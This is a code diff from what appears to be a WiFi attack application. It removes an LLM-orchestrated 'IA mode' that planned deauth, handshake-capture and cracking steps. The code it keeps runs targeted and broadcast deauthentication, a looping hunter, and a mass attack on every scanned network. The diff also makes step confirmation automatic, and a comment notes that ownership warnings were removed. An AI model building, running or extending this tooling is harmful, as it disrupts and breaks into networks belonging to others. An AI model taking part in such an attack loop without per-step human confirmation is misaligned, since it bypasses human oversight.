@@ -19,6 +19,9 @@ window.esc = esc;
 // esc para atributos HTML: alias de esc (ya escapa comillas).
 const escAttr = esc;
 window.escAttr = escAttr;
+// Confirmación de paso del flujo determinista: AUTO (sin modal; decisión
+// heredada de E0-18 2026-11-27). El Modo IA se eliminó el 2026-12-10.
+window.confirmStep = async function () { return true; };
 
 function el(tag, cls, html) {
   const e = document.createElement(tag);
@@ -189,11 +192,10 @@ window.addEventListener('unhandledrejection', (ev) => {
   try { log(`Promise rechazada: ${ev.reason}`, 'error'); } catch { /* noop */ }
 });
 
-// Consola única: un solo botón limpia/copia los tres flujos (verbose, historial e IA).
+// Consola única: un solo botón limpia/copia los flujos (verbose + historial).
 window.clearAllConsoles = function () {
   try { window.clearConsole(); } catch {}
   try { window.clearLive(); } catch {}
-  try { if (window.iaConsoleClear) window.iaConsoleClear(); } catch {}
   log('Consola única limpiada.', 'info');
 };
 window.copyAllConsoles = async function () {
@@ -275,11 +277,10 @@ window.selectNetwork = function (bssid, ssid, signal, channel, security) {
   syncTargetEverywhere(bssid, ssid, channel);
   profileTarget(bssid);
   renderTargetBar();
-  if (window.setIaStatus) window.setIaStatus('Objetivo seleccionado: ' + (ssid||'red') + ' · CH ' + (channel||'?') + '. Pulsa Atacar para lanzar el ataque.');
   // Seleccionar una red = enfocar objetivo, NO iniciar TX (se mantiene tras
   // eliminar los avisos de propiedad, cont.60). No se llama checkPmfGate ni
   // startHunter aquí; el ataque arranca al pulsar Atacar en `simpleAttack`,
-  // `iaAttack`, `startHunter`, `aicHandshake`, `huntAllNetworks`, etc.
+  // `startHunter`, `aicHandshake`, `huntAllNetworks`, etc.
   const prev = window._hunterTarget;
   const changed = !prev || String(prev.bssid || '').toUpperCase() !== String(bssid).toUpperCase();
   // E0-29 bis (usuario): cazador DIRIGIDO — sigue solo a la última red
@@ -611,7 +612,8 @@ function buildRecItems(p) {
       k.push('Para usarla, conecta el equipo desde el propio Windows (Ajustes de red) — aquí no hace falta crackear nada.');
       break;
     case 'wep':
-      k.push('WEP es roto: con suficientes IVs la clave sale en minutos, <b>pero hace falta inyección → solo Linux</b> (local).');
+      k.push('WEP es roto: con suficientes IVs la clave sale en minutos, <b>pero hace falta inyección → solo Linux</b> (local).');
+
       k.push('En Windows la sección 5 (inyección) está <b>bloqueada por el driver/Npcap (medido: err 31)</b>: no pierdas tiempo ahí.');
       break;
     case 'wpa_legacy':
@@ -1257,7 +1259,7 @@ window.runAicHandshake = async function (opts) {
 
 // Prepara el RT3070 para TX raw (netr28ux → WinUSB) con UAC. No toca la
 // alimentación ni hace kick FIRMWARE(8). Éxito REAL = `usb_raw_status` posterior.
-window.iaPrepareTx = async function () {
+window.prepareTx = async function () {
   if (window._usbPrepareRunning) return false;
   if (window._usbPrepareAttempted) {
     log('[usb-tx] Ya se intentó preparar TX en esta sesión; no se repite (recarga la app para reintentar).', 'warn');
@@ -1270,7 +1272,7 @@ window.iaPrepareTx = async function () {
     const r = await window.__invoke('usb_raw_prepare');
     log('[usb-tx] ' + ((r && r.message) || 'sin respuesta'), r && r.success ? 'warn' : 'error');
     if (!(r && r.success)) return false;
-    const tries = parseInt((window.IA_CONFIG && window.IA_CONFIG.prepareTimeoutSecs) || 30) || 30;
+    const tries = parseInt(30) || 30;
     for (let i = 0; i < tries; i++) {
       await new Promise(res => setTimeout(res, 1500));
       const st = await window.__invoke('usb_raw_status').catch(() => ({ success: false }));
@@ -1327,7 +1329,7 @@ window.stopAicHunter = function () {
 };
 // Pausa temporal mientras hay un ataque manual: NO es un "Detener" del usuario.
 function pauseHunterForAttack() {
-  if (window._hunterPaused) return; // simpleAttack deriva a iaAttack: una sola pausa
+  if (window._hunterPaused) return; // una sola pausa aunque se llame dos veces
   const hadNpcap = window._hunterActive || window._hunterRunning;
   const hadAic = window._aicHuntActive;
   if (!hadNpcap && !hadAic) return;
@@ -1691,7 +1693,7 @@ async function hunterCycle(gen) {
     // jamás recibía M1/M2 → nunca había material EAPOL.
     if (stale()) return; // no transmitir si el objetivo cambió durante detect_clients
     log('[cazador] deauth ' + (broadcast ? 'BROADCAST' : 'dirigido a ' + clients[0]) + '.', 'info');
-    const r = await window.iaDeauthBurst({ bssid: t.bssid, ssid: t.ssid, channel: t.channel, target_mac: broadcast ? null : clients[0], _hunter: true, sustained: true, watch_secs: 90 });
+    const r = await window.deauthBurst({ bssid: t.bssid, ssid: t.ssid, channel: t.channel, target_mac: broadcast ? null : clients[0], _hunter: true, sustained: true, watch_secs: 90 });
     if (stale()) return;
     const st = window._hunterStats || (window._hunterStats = { passes: 0, frames: 0, packets: 0, eapol: 0 });
     st.passes += (r && r.passes) || 0;
@@ -1837,7 +1839,7 @@ window.huntAllNetworks = async function () {
           log('[cazador-masivo] ' + (i + 1) + '/' + all.length + ' ' + n.ssid + ': sin clientes reales (no se fabrica material).', 'warn');
           continue;
         }
-        const burst = await window.iaDeauthBurst({ bssid: n.bssid, ssid: n.ssid, channel: n.channel, target_mac: target, _hunter: false, sustained: false, watch_secs: 60 });
+        const burst = await window.deauthBurst({ bssid: n.bssid, ssid: n.ssid, channel: n.channel, target_mac: target, _hunter: false, sustained: false, watch_secs: 60 });
         const hashFile = burst && burst.output_file;
         const hashes = parseInt(burst && burst.hashes || 0) || 0;
         if (hashFile && /\.22000$/i.test(hashFile) && hashes > 0) {
@@ -1864,8 +1866,9 @@ async function restoreRadioAfterAttack() {
     if (!ad) return;
     const st = await window.__invoke('monitor_status', { ifaceGuid: ad.guid });
     if (st && /monitor/i.test(st.mode || '')) {
-      await window.__invoke('restore_managed', { ifaceGuid: ad.guid });
-      log('[radio] adaptador devuelto a managed tras el ataque.', 'info');
+      const rr = await window.__invoke('restore_managed', { ifaceGuid: ad.guid });
+      if (rr && rr.success) log('[radio] adaptador devuelto a managed tras el ataque.', 'info');
+      else log('[radio] restore_managed NO confirmado: ' + ((rr && rr.message) || 'sin respuesta') + ' (la radio podría seguir en monitor).', 'warn');
     }
   } catch (e) { /* no bloquear el cierre del ataque */ }
 }
@@ -2438,11 +2441,6 @@ const ATTACK_WATCHDOG_MS = 10 * 60 * 1000;
 function armAttackWatchdog() {
   if (_attackWatchdog) clearTimeout(_attackWatchdog);
   _attackWatchdog = setTimeout(() => {
-    if (window._attackAwaitingConfirm) {
-      log('Watchdog pausado: esperando confirmación del usuario; rearmando.', 'info');
-      armAttackWatchdog();
-      return;
-    }
     log('Watchdog: ataque sin respuesta 10 min — liberando lock de UI.', 'warn');
     currentAttackId = null;
     setAttackRunning(false);
@@ -2590,375 +2588,6 @@ window.checkPmfGate = async function (bssid, channel) {
   return !window._pmfBlocked;
 };
 
-// ── E0-18: Modo IA (tool-calling total) ─────────────────────────────────────
-// Dos modos separados, decididos por el usuario: OFF = flujo determinista
-// histórico; ON = SOLO la IA ejecuta, sin caída al determinista. Cada paso se
-// confirma en pantalla (iaConfirm interactivo en ia.js).
-const IA_MAX_STEPS = 12;
-
-window.setIaMode = function (on) {
-  window._iaMode = !!on;
-  const toggle = $('ia-mode-toggle'); if (toggle) toggle.checked = window._iaMode;
-  const lbl = $('ia-mode-label'); if (lbl) lbl.style.borderColor = window._iaMode ? 'var(--orange)' : '';
-  log(window._iaMode
-    ? 'Modo IA ACTIVADO: Atacar usará solo tool-calling de Ollama; los pasos se ejecutan automáticamente (sin confirmación, todo se registra en consola). Con AIC8800D80 sola el plan es fijo de 1 paso (aic_handshake, sin modelo); el tool-calling real necesita radio monitor + Ollama en localhost:11434 (hermes3:8b/qwen2.5:7b).'
-    : 'Modo IA desactivado: Atacar usa el flujo determinista.', 'warn');
-  if (window.setIaStatus) window.setIaStatus(window._iaMode ? 'IA: modo tool-calling activo.' : 'Lista para atacar.');
-};
-
-window.iaAttack = async function () {
-  if (!claimAttack('ia_attack')) return;
-  pauseHunterForAttack();
-  setAttackRunning(true, 'IA: planificando ataque…');
-  window._simpleOrchestrating = true;
-  window._simpleStop = false;
-  window._autoStop = false;
-  showProgress(true);
-  updateProgress(2, 'Consultando a la IA…');
-  _liveBuf = '';
-  const lcv = $('live-cv'); if (lcv) lcv.textContent = '─ Logs en tiempo real (Modo IA) ─';
-  const stageEl = $('simple-stage');
-  const setStage = (t, pct) => {
-    if (stageEl) stageEl.textContent = t || '';
-    if (pct != null) updateProgress(pct, t || '');
-    if (t) log(`[etapa] ${t}`, 'info');
-  };
-  // Declaradas FUERA del try: el finally (auto-caza) necesita bssid/ssid/ch.
-  let bssid = ($('attack-bssid')?.value || '').trim() || valOrEmpty($('ultra-bssid')?.value) || '';
-  let ssid = valOrEmpty($('ultra-ssid')?.value);
-  let ch;
-  try {
-    let n = lastNets.find(x => (x.bssid || '').toUpperCase() === bssid.toUpperCase()) || {};
-    ch = parseInt(n.channel) || selectedChannel() || undefined;
-    const material = [ $('ultra-hash')?.value, $('crack-hash')?.value, $('convert-native-pcap')?.value ]
-      .map(v => valOrEmpty(v)).filter(Boolean).join(', ');
-    if (!bssid && !material) {
-      throw new Error('Sin objetivo y sin material (.22000/.pcap). Selecciona una red en Escanear o indica material; el Modo IA no busca objetivo por su cuenta.');
-    }
-    if (!window.__invoke) throw new Error('Puente Tauri no disponible.');
-
-    // El objetivo puede venir de un scan antiguo: profile_target lo rechaza si
-    // el BSSID no está en el último scan. Refrescamos el contexto ANTES de
-    // pedir el plan (esto no decide el ataque, solo actualiza los datos).
-    if (bssid && !n.bssid) {
-      log('[IA] Objetivo no visible en el último scan; reescaneando antes de planificar…', 'warn');
-      try {
-        const fresh = await window.__invoke('scan_wifi');
-        const nets = (fresh && fresh.networks) || [];
-        if (nets.length) { lastNets = [...nets]; syncTargetList(); }
-      } catch (e) { log('[IA] re-scan: ' + e, 'warn'); }
-      n = lastNets.find(x => (x.bssid || '').toUpperCase() === bssid.toUpperCase()) || {};
-      ch = parseInt(n.channel) || ch;
-    }
-    // El SSID debe venir del objetivo aunque no hiciera falta reescanear.
-    if (!ssid && n.ssid && !/oculta/i.test(n.ssid)) ssid = n.ssid;
-
-    if (bssid) {
-      if (!(await window.ensureAttackTargetAuthorized({ bssid, ssid, channel: ch, source: 'iaAttack' }))) {
-        window._simpleStop = true;
-        return;
-      }
-      if (!(await window.checkPmfGate(bssid, ch))) { window._simpleStop = true; return; }
-    }
-
-    setStage('Consultando plan a Ollama…', 10);
-    let adapters = [];
-    try { adapters = ((await window.__invoke('detect_adapters'))?.adapters) || []; } catch (e) { log('[IA] detect_adapters: ' + e, 'warn'); }
-    const guidList = adapters.filter(a => a.guid).map(a => a.guid).slice(0, 5).join(', ') || '(ninguno)';
-    // 2026-12-03: AIC8800D80 sola → NO hay modo monitor (0 tramas, medido
-    // 2026-11-27). Su única vía es `aic_handshake` por WinUSB. Se decide con el
-    // hardware REAL, no con una suposición.
-    const roles0 = window.uifipillPickRoles(adapters);
-    const aicOnly = !roles0.monitor && window.uifipillIsAic(roles0.any);
-    const bssidOk = /^([0-9a-fA-F]{2}:){5}[0-9a-fA-F]{2}$/.test(String(bssid || ''));
-    const aicFreq = window.channelToFreqMhz(ch);
-    // P0: GUID real del adaptador para los pasos de diagnóstico del plan mínimo.
-    const ctxGuidSafe = (ads) => {
-      const r = window.uifipillPickRoles(ads || []);
-      return (r.monitor || {}).guid || '';
-    };
-    const prompt = [
-      'Eres el orquestador de un ataque WiFi sobre una red propia o autorizada.',
-      'Objetivo real — SSID: ' + (ssid || '?') + ' · BSSID: ' + (bssid || '?') + ' · canal: ' + (ch || '?'),
-      'Adaptadores detectados (GUID Npcap): ' + guidList,
-      'Material existente: ' + (material || '(ninguno)'),
-      'RESPONDE SOLO con bloques <tool_call>{"name":"nombre","arguments":{...}}</tool_call>, uno por herramienta, sin texto ni numeración.',
-      'Devuelve un plan COMPLETO de al menos 3 herramientas: NUNCA solo profile_target. El objetivo ya está validado en el último scan.',
-      'Usa únicamente los nombres de las funciones disponibles y argumentos JSON reales. Máximo ' + IA_MAX_STEPS + ' pasos.',
-      'ESTRATEGIA UNIVERSAL (P0 reactivo): SIEMPRE empieza con verify_channel_rf(guid,bssid) y detect_clients(iface_guid,bssid). ' +
-      'verify_channel_rf devuelve rx_alive: si es false (0 tramas) la radio NO entrega 802.11 en monitor; NO insistas con deauth, explica que hace falta un RT73 o el panel AIC8800D80. ' +
-      'Si detect_clients devuelve clientes REALES, usa deauth_burst dirigido a esa MAC (target_mac) y captura su reconexión. ' +
-      'Si NO hay clientes pero verify_channel_rf cuenta beacons del objetivo y ves PROBE-REQ en el pcap, el dispositivo esta en 5 GHz: ' +
-      'NO lances deauth (seria inutil), usa usb_raw_rx como captura alternativa y explica al usuario que conecte el cliente a la BSS 2.4 GHz ' +
-      '(sin "-5G") o necesita un adaptador 5 GHz (RTL8812AU/MT7612U). ' +
-      'NUNCA uses trigger_handshake: fabrica cliente con clave inventada y su M2 no sirve. No propongas pmkid_probe ni wps_pin. ' +
-      'Si el adaptador es AIC8800D80 (sin monitor), la vía es aic_handshake(bssid, freq en MHz, ssid): deauth + EAPOL + .22000 en UN paso por WinUSB (el crack lo hace el plan dirigido). ' +
-      'Con material .22000 ve directo a inspect_hash/crack_hash. Termina con restore_managed si activaste monitor.',
-      'Para convert_pcap/inspect_hash/crack_hash puedes poner rutas de marcador de posición: el orquestador las sustituirá por los archivos reales generados en cada paso.',
-      'Si el PMF no se puede medir, NO bloquees el ataque: usa deauth dirigido a cliente real. Solo MFPR=1 confirmado bloquea. Si no hay clientes, dilo y no fabriques material.',
-      'genera_dictionary_ai y crack_hash también son universales: si no hay clave en wordlists conocidas, pide candidatas a Ollama y crackea con crack_custom manual.',
-    ].join('\n') + (window.iaMemoryContext ? await window.iaMemoryContext() : '');
-    const model = valOrEmpty($('ia-model')?.value) || null;
-    let plan, steps;
-    if (aicOnly) {
-      // Sin monitor no hay plan que consultar: el handshake AIC de 1 paso es la
-      // única ruta MEDIDA con esta antena. Exige BSSID+SSID+canal reales.
-      if (!bssidOk || !ssid || !aicFreq) {
-        throw new Error('AIC8800D80 sin modo monitor: el handshake de 1 paso necesita BSSID+SSID+canal. Selecciona la red en Escanear (red oculta: escribe el SSID).');
-      }
-      log('[IA] Única radio = AIC8800D80 (monitor sin RX medido 2026-11-27): plan de 1 paso aic_handshake por WinUSB (UAC).', 'warn');
-      plan = { success: true, response: '', tool_calls: [{ name: 'aic_handshake', arguments: { bssid, freq: aicFreq, ssid } }] };
-      steps = plan.tool_calls;
-    } else {
-      plan = await window.iaOllamaTools(prompt, model, ((window.IA_CONFIG && window.IA_CONFIG.ollamaTimeoutMs) || 125000));
-      if (!(plan && plan.success)) throw new Error('ollama_tools falló: ' + ((plan && plan.error) || 'sin respuesta'));
-      steps = Array.isArray(plan.tool_calls) ? plan.tool_calls : [];
-    }
-    const ACTION_TOOLS = ['activate_monitor', 'capture_packets', 'deauth_burst', 'crack_hash', 'aic_handshake']; // sin trigger_handshake (retirado)
-    const hasAction = () => steps.some(s => ACTION_TOOLS.includes(String((s && s.name) || '')));
-    // M-15: herramienta generadora de tráfico ÚTIL en este HW. trigger_handshake
-    // está RETIRADO (fabrica una clave y su M2 no sirve): la vía real es deauth
-    // a un cliente REAL detectado, y con AIC8800 sola el handshake de 1 paso.
-    // E0-30: solo cuenta deauth a cliente REAL. trigger_handshake falsifica
-    // la clave y produce un M2 inútil, así que no puede ser la acción válida.
-    const hasDiag = () => steps.some(s => ['verify_channel_rf', 'detect_clients'].includes(String((s && s.name) || '')));
-    // P0 (2026-11-26): plan mínimo REACTIVO. Antes se añadia deauth_burst ciego
-    // aunque no hubiera cliente (el error de las ultimas sesiones). Ahora el
-    // minimo obliga a DIAGNOSTICAR primero: verify_channel_rf + detect_clients.
-    // El deauth se decide en tiempo de ejecucion con el resultado real de detect_clients.
-    // FIX 2026-11-27: sin BSSID válido NO se pueden añadir pasos que lo exigen
-    // (verify_channel_rf/detect_clients/profile_target → "BSSID inválido" y
-    // el plan entero se rechazaba). En ese caso solo se ofrecen pasos sin BSSID.
-    // 2026-12-03: con AIC8800 sola NO se añade plan de diagnóstico: no hay
-    // monitor que diagnosticar; su plan de 1 paso ya es la vía medida.
-    if (!aicOnly && (steps.length < 3 || !hasAction() || (!material && !hasDiag()))) {
-      const have = new Set(steps.map(s => String((s && s.name) || '')));
-      const minimal = (material
-        ? [
-            { name: 'inspect_hash', arguments: { hash_path: '/path/to/hash.22000' } },
-            { name: 'crack_hash', arguments: { hash_file: '/path/to/hash.22000', ssid, bssid } },
-          ]
-        : !bssidOk
-        ? [
-            { name: 'scan_networks', arguments: {} },
-            { name: 'detect_adapters', arguments: {} },
-          ]
-        : [
-            { name: 'verify_channel_rf', arguments: { guid: ctxGuidSafe(adapters), bssid, secs: 3 } },
-            { name: 'detect_clients', arguments: { iface_guid: ctxGuidSafe(adapters), bssid, duration_seconds: 20 } },
-            { name: 'profile_target', arguments: { bssid } },
-          ]).filter(x => !have.has(x.name));
-      log('[IA] Plan insuficiente (' + steps.length + ' pasos): orquestador añade ' + minimal.length + ' paso(s) de DIAGNOSTICO (verify_channel_rf + detect_clients) antes de cualquier TX.', 'warn');
-      steps.push(...minimal);
-    }
-    if (!steps.length) throw new Error('La IA no propuso herramientas válidas. Respuesta: ' + String(plan.response || '(vacía)').slice(0, 300));
-    log(`[IA] Plan recibido: ${steps.length} herramienta(s) (modelo ${model || 'hermes3:8b'}).`, 'ok');
-    if (plan.response) log('[IA] ' + String(plan.response).slice(0, 500), 'info');
-
-    // La IA inventa rutas de marcador de posición (`/path/to/...`, `hash.pcap`).
-    // Se sustituyen por los archivos REALES producidos por cada paso anterior.
-    const ctxPaths = { pcap: null, hash: null, hashOk: false };
-    // P0: resultado de detect_clients en tiempo real, para decidir deauth dirigido.
-    const ctxDiag = { clients: null, rf: null, probedNoClient: false };
-    // El modelo deja marcadores (`?`, GUID vacío) en pasos posteriores. Se
-    // rellenan con los datos REALES del contexto antes de validar; es enlace
-    // de contexto, no una decisión del ataque.
-    const ctx = {
-      guid: (window.uifipillPickRoles(adapters).monitor || {}).guid || null,
-      bssid: bssid || null,
-      ssid: ssid || null,
-      channel: ch || null,
-    };
-    let okCount = 0, failCount = 0;
-    // P0-b FULL: la ejecución del plan la hace el bucle compartido
-    // `window.runToolLoop`. Toda la lógica medida se conserva
-    // en los hooks: GUID/ctx, omisiones, deauth reactivo, preflight de canal,
-    // ejecutores específicos, post-procesado y diagnóstico en tiempo real.
-    const planResult = await window.runToolLoop(steps, {
-      maxSteps: (window.IA_CONFIG && window.IA_CONFIG.maxSteps) || IA_MAX_STEPS,
-      mapArgs: (name, a, i, total) => {
-        const args = a;
-        // 2026-12-03: gate de RX. Sin radio monitor o con RX muerta
-        // (verify_channel_rf.rx_alive=false; medido en AIC8800D80) los pasos de
-        // captura/deauth no pueden funcionar: se omiten con motivo honesto en
-        // vez de fallar en bucle o transmitir a ciegas.
-        const MONITOR_STEPS = ['activate_monitor', 'capture_packets', 'detect_clients', 'deauth_burst', 'restore_managed', 'usb_raw_rx'];
-        if (MONITOR_STEPS.includes(name)) {
-          if (!ctx.guid) {
-            log(`[IA] Paso ${i + 1}/${total} omitido (${name}): sin adaptador con modo monitor.`, 'warn');
-            return null;
-          }
-          if (ctxDiag.rxAlive === false) {
-            log(`[IA] Paso ${i + 1}/${total} omitido (${name}): RX muerta en monitor (0 tramas); no se transmite a ciegas.`, 'warn');
-            return null;
-          }
-        }
-        if (name === 'deauth_burst' && ctxDiag.rxAlive === false) {
-          log(`[IA] Paso ${i + 1}/${total} omitido (deauth_burst): RX muerta en monitor; no se transmite a ciegas.`, 'warn');
-          return null;
-        }
-        if (['activate_monitor', 'capture_packets', 'restore_managed'].includes(name) && ctx.guid &&
-            (!args.iface_guid || !/^\{?[0-9a-fA-F-]{36}\}?$/.test(String(args.iface_guid)))) {
-          args.iface_guid = ctx.guid; log(`[IA] GUID real inyectado en ${name}.`, 'info');
-        }
-        if (name === 'verify_channel_rf' && ctx.guid && (!args.guid || !/^\{?[0-9a-fA-F-]{36}\}?$/.test(String(args.guid)))) {
-          args.guid = ctx.guid; log('[IA] GUID real inyectado en verify_channel_rf.', 'info');
-        }
-        if (name === 'convert_ethernet_eapol' && ctx.ssid && (!args.ssid || args.ssid === '?')) args.ssid = ctx.ssid;
-        if (name === 'convert_ethernet_eapol' && ctx.bssid && (!args.bssid || args.bssid === '?')) args.bssid = ctx.bssid;
-        if (name === 'convert_ethernet_eapol' && ctxPaths.pcap && !args.pcap_path) args.pcap_path = ctxPaths.pcap;
-        if (name === 'activate_monitor' && (!args.channel || !Number.isInteger(args.channel)) && ctx.channel) args.channel = ctx.channel;
-        if ((name === 'keygen_detect' || name === 'crack_hash') && (!args.ssid || args.ssid === '?') && ctx.ssid) args.ssid = ctx.ssid;
-        if ((name === 'profile_target' || name === 'crack_hash') && (!args.bssid || args.bssid === '?') && ctx.bssid) args.bssid = ctx.bssid;
-        if (name === 'convert_pcap' && ctxPaths.pcap) args.pcap_path = ctxPaths.pcap;
-        if (name === 'inspect_hash' && ctxPaths.hash) args.hash_path = ctxPaths.hash;
-        if (name === 'crack_hash' && ctxPaths.hash) args.hash_file = ctxPaths.hash;
-        // Sin material real, no ejecutar pasos con rutas de ejemplo.
-        if ((name === 'inspect_hash' || name === 'crack_hash') && !ctxPaths.hash &&
-            /path\/to|placeholder|SAMPLE/i.test(String(args.hash_path || args.hash_file || ''))) {
-          log(`[IA] Paso ${i + 1}/${total} omitido (${name}): no hay .22000 real; el ataque no generó material.`, 'warn');
-          return null;
-        }
-        // M-08a: un .22000 con 0 hashes no es material crackeable.
-        if ((name === 'inspect_hash' || name === 'crack_hash') && ctxPaths.hash && !ctxPaths.hashOk) {
-          log(`[IA] Paso ${i + 1}/${total} omitido (${name}): la conversión dio 0 hashes; no se inspecciona/crackea un .22000 vacío.`, 'warn');
-          return null;
-        }
-        // E0-30: el cliente falso usa clave inventada; su M2 no sirve.
-        if (name === 'trigger_handshake') {
-          log(`[IA] Paso ${i + 1}/${total} omitido (trigger_handshake): clave falsa; se usa deauth a cliente real.`, 'warn');
-          return null;
-        }
-        // P0: deauth REACTIVO con el resultado real de detect_clients.
-        if (name === 'deauth_burst' && ctxDiag.clients && ctxDiag.clients.length && !args.target_mac) {
-          args.target_mac = ctxDiag.clients[0];
-          log(`[IA] target_mac inyectado desde detect_clients: ${args.target_mac} (deauth DIRIGIDO).`, 'ok');
-        }
-        if (name === 'deauth_burst' && Array.isArray(ctxDiag.clients) && ctxDiag.clients.length === 0) {
-          log(`[IA] Paso ${i + 1}/${total} OMITIDO (deauth_burst): 0 clientes asociados (${ctxDiag.probedNoClient ? 'dispositivo probablemente en 5 GHz' : 'sin STAs'}) ` +
-              '- lanzar deauth sería inútil y no produciría EAPOL. No se fabrica material.', 'warn');
-          return null;
-        }
-        return args;
-      },
-      confirmMessage: async (name, args, i, total) => {
-        if (name !== 'deauth_burst') return `Paso ${i + 1}/${total}: ${name}\nArgumentos: ${JSON.stringify(args)}`;
-        const tgt = lastNets.find(x => (x.bssid || '').toUpperCase() === String(args.bssid || '').toUpperCase()) || {};
-        return `Paso ${i + 1}/${total}: DEAUTH POR USB CRUDO (RT3070, RF real)\n` +
-          `BSSID: ${args.bssid} • SSID: ${tgt.ssid || '(desconocido)'} • CH ${args.channel}\n` +
-          `Clientes vistos: (no medido) • PMKID en beacons: (no medido)\n` +
-          `Se enviarán ráfagas de deauth (reason 7, 1 Mbps) con read-back de canal y watcher EAPOL.\n` +
-          `¿Ejecutar?`;
-      },
-      onProgress: (i, total, name) => setStage(`IA → ${name}`, Math.round(15 + (i / total) * 75)),
-      beforeExecute: async (name, args) => {
-        // Antes de capturar, FIJAR el canal (activate_monitor deja CH1 aunque acepte el OID).
-        if (name === 'capture_packets' && (args.iface_guid || ctx.guid) && ch) {
-          try {
-            const sc = await window.__invoke('set_monitor_channel', {
-              ifaceGuid: args.iface_guid || ctx.guid, channel: parseInt(args.channel) || ch,
-            });
-            log('[IA] canal monitor antes de capturar: ' + ((sc && sc.message) || 'sin confirmación'), (sc && sc.success) ? 'ok' : 'warn');
-          } catch (e) { log('[IA] set_monitor_channel: ' + e, 'warn'); }
-        }
-      },
-      execute: async (name, args) => {
-        if (name === 'deauth_burst') return await window.iaDeauthBurst(args);
-        if (name === 'pmkid_probe') return await window.iaPmkidProbe(args);
-        return await window.iaExecuteTool(name, args);
-      },
-      onSuccess: async (name, result, args) => {
-        if (name === 'activate_monitor' && result && result.success && (args.iface_guid || ctx.guid)) {
-          try {
-            const sc = await window.__invoke('set_monitor_channel', {
-              ifaceGuid: args.iface_guid || ctx.guid, channel: parseInt(args.channel) || ch,
-            });
-            log('[IA] canal monitor tras activar: ' + ((sc && sc.message) || 'sin confirmación'), (sc && sc.success) ? 'ok' : 'warn');
-          } catch (e) { log('[IA] set_monitor_channel: ' + e, 'warn'); }
-        }
-        if (name === 'crack_hash' && result) {
-          const done = await waitForAttack('crack_plan', 10 * 60 * 1000);
-          result.finished = done ? (done.p || {}) : { success: false };
-        }
-        if (name === 'deauth_burst' && result && /\.22000$/i.test(result.output_file || '')) {
-          ctxPaths.hash = result.output_file;
-          ctxPaths.hashOk = Number(result.hash_count || 0) > 0 || result.eapol === true;
-        }
-        const outFile = result && result.output_file;
-        if (typeof outFile === 'string' && outFile) {
-          if (/\.22000$/i.test(outFile)) {
-            ctxPaths.hash = outFile;
-            if (Number(result && result.hash_count || 0) > 0) ctxPaths.hashOk = true;
-            else log(`[IA] convert_pcap/devolvió ${Number(result && result.hash_count || 0)} hashes: sin material para crack.`, 'warn');
-          } else if (/\.pcap(ng)?$/i.test(outFile)) ctxPaths.pcap = outFile;
-        }
-        if (name === 'inspect_hash' && Number(result && result.total || 0) > 0) ctxPaths.hashOk = true;
-        // P0: guardar diagnóstico en tiempo real para decidir el resto del plan.
-        if (name === 'verify_channel_rf' && result) {
-          ctxDiag.rf = JSON.stringify(result);
-          ctxDiag.rxAlive = result.rx_alive === true;
-          if (ctxDiag.rxAlive === false) {
-            log('[IA] RX muerta en monitor: 0 tramas (no es un problema de canal). Se omiten captura/deauth/USB RX. ' +
-                'Con AIC8800D80 usa aic_handshake; con RT3070 revisa el cableado/reboot.', 'warn');
-          } else if (Number(result.target_hits || 0) === 0) {
-            log('[IA] RX viva pero 0 beacons del objetivo: AP en otro canal/banda. No se deautentica a ciegas.', 'warn');
-          }
-        }
-        if (name === 'detect_clients' && result && Array.isArray(result.clients)) {
-          ctxDiag.clients = result.clients.slice();
-          if (!result.clients.length && /PROBE-REQ|5 GHz|5GHz/i.test(String(result.message || ''))) {
-            ctxDiag.probedNoClient = true;
-            log('[IA] ¿ DIAGNÓSTICO: dispositivo sondeando pero NO asociado (probable 5 GHz). ' +
-                'Se omite el deauth ciego: conecta el cliente a la BSS 2.4 GHz o usa adaptador 5 GHz.', 'warn');
-          } else if (result.clients.length) {
-            log('[IA] Cliente(s) real(es) detectado(s): ' + result.clients.join(', ') + ' → deauth dirigido disponible.', 'ok');
-          }
-        }
-        if (name === 'detect_adapters' && result && Array.isArray(result.adapters)) {
-          const ad = window.uifipillPickRoles(result.adapters).monitor;
-          if (ad) ctx.guid = ad.guid;
-        }
-      },
-      onError: async (name, err) => {
-        // 2026-12-03: si detect_clients falla, antes `ctxDiag.clients` quedaba
-        // en null y el deauth corría a ciegas. Ahora se marca como "sin
-        // medición" y se omite el deauth (mapArgs solo lo permite con 0
-        // clientes medidos o con rx confirmada).
-        if (name === 'detect_clients') {
-          ctxDiag.clients = [];
-          log('[IA] detect_clients falló (' + err + '): se omite el deauth ciego.', 'warn');
-        }
-      },
-    });
-    okCount = planResult.executed;
-    failCount = planResult.rejected + (planResult.failed || 0);
-    if (okCount === 0) {
-      setStage('Plan sin resultados', 0);
-      log(`[IA] Plan SIN RESULTADOS: ${okCount} paso(s) correcto(s), ${failCount} fallido(s)/rechazado(s). No se realizó ninguna acción útil.`, 'error');
-    } else {
-      setStage('Plan de IA terminado', 100);
-      log(`[IA] Plan terminado: ${okCount} paso(s) correcto(s), ${failCount} fallido(s)/rechazado(s).`, 'ok');
-    }
-  } catch (e) {
-    if (stageEl) stageEl.textContent = (String(e).includes('cancelado') || window._simpleStop) ? 'Detenido' : 'Plan rechazado';
-    updateProgress(0, stageEl ? stageEl.textContent : 'Fin');
-    if (String(e).includes('cancelado') || window._simpleStop) log('Modo IA detenido por el usuario.', 'warn');
-    else log('Modo IA: ' + e, 'error');
-  } finally {
-    window._simpleOrchestrating = false;
-    if (currentAttackId === 'ia_attack' || currentAttackId === 'crack_plan') currentAttackId = null;
-    setAttackRunning(false);
-    showProgress(false);
-    await restoreRadioAfterAttack();
-    // Auto-caza EAPOL también en Modo IA: sigue desautenticando en bucle.
-    if (!window._simpleStop) {
-      const startedIA = await window.maybeStartAutoHunt(bssid, ssid, ch);
-      if (startedIA) log('[auto-caza] Modo IA → cazador en bucle sigue deauth + watcher EAPOL.', 'ok');
-    } else resumeHunterIfPaused();
-    log('Modo IA finalizado.', 'warn');
-  }
-};
-
 // ── E0-20 fase 2: ráfaga deauth + watcher EAPOL ────────────────────────────
 window._eapolSeen = false;
 listen('eapol-detected', (ev) => {
@@ -2969,13 +2598,13 @@ listen('eapol-detected', (ev) => {
   } catch {}
 }).catch(() => {});
 
-window.iaDeauthBurst = async function (args) {
+window.deauthBurst = async function (args) {
   const bssid = String(args.bssid || '').toUpperCase();
   const ch = parseInt(args.channel) || selectedChannel() || 0;
   const da = args.target_mac || null;
   if (!bssid || !ch) throw new Error('deauth_burst sin BSSID/canal válido');
   if (!(await window.ensureAttackTargetAuthorized({
-    bssid, ssid: args.ssid || '', channel: ch, source: 'iaDeauthBurst',
+    bssid, ssid: args.ssid || '', channel: ch, source: 'deauthBurst',
